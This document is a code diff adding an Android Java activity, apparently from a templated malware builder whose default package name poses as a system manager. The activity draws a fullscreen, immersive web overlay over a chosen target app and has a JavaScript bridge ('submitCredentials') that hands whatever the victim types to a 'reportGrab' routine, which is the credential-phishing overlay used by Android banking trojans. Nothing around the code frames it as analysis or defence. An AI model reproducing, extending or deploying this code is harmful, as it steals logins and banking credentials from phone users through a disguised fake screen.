@@ -1,0 +1,96 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import android.app.Activity;
+import android.os.Bundle;
+import android.view.View;
+import android.view.WindowManager;
+import android.webkit.JavascriptInterface;
+import android.webkit.WebSettings;
+import android.webkit.WebView;
+import android.webkit.WebViewClient;
+
+import {{ config.android.package | default('com.android.system.manager') }}.modules.OverlayManager;
+
+public class OverlayActivity extends Activity {
+    private String targetPkg;
+    private WebView webView;
+
+    @Override
+    protected void onCreate(Bundle savedInstanceState) {
+        super.onCreate(savedInstanceState);
+
+        targetPkg = getIntent().getStringExtra("pkg");
+        if (targetPkg == null || targetPkg.isEmpty()) { finish(); return; }
+
+        String html = OverlayManager.getHtml(this, targetPkg);
+        if (html == null || html.isEmpty()) { finish(); return; }
+
+        getWindow().addFlags(
+            WindowManager.LayoutParams.FLAG_FULLSCREEN
+            | WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON
+        );
+        getWindow().getDecorView().setSystemUiVisibility(
+            View.SYSTEM_UI_FLAG_LAYOUT_STABLE
+            | View.SYSTEM_UI_FLAG_LAYOUT_FULLSCREEN
+            | View.SYSTEM_UI_FLAG_FULLSCREEN
+            | View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY
+        );
+
+        webView = new WebView(this);
+        WebSettings ws = webView.getSettings();
+        ws.setJavaScriptEnabled(true);
+        ws.setDomStorageEnabled(true);
+        ws.setUseWideViewPort(true);
+        ws.setLoadWithOverviewMode(true);
+
+        webView.setWebViewClient(new WebViewClient() {
+            @Override
+            public boolean shouldOverrideUrlLoading(WebView view, String url) {
+                return true;
+            }
+        });
+
+        webView.addJavascriptInterface(new JsBridge(), "Android");
+        webView.loadDataWithBaseURL("https://localhost", html, "text/html", "UTF-8", null);
+        setContentView(webView);
+        overridePendingTransition(0, 0);
+    }
+
+    private class JsBridge {
+        @JavascriptInterface
+        public void submitCredentials(String json) {
+            OverlayManager.reportGrab(targetPkg, json);
+            runOnUiThread(() -> finish());
+        }
+
+        @JavascriptInterface
+        public void close() {
+            runOnUiThread(() -> finish());
+        }
+
+        @JavascriptInterface
+        public String getPackage() {
+            return targetPkg;
+        }
+    }
+
+    @Override
+    public void onBackPressed() {
+        finish();
+    }
+
+    @Override
+    public void finish() {
+        super.finish();
+        overridePendingTransition(0, 0);
+    }
+
+    @Override
+    protected void onDestroy() {
+        if (webView != null) {
+            webView.removeJavascriptInterface("Android");
+            webView.destroy();
+        }
+        super.onDestroy();
+    }
+}
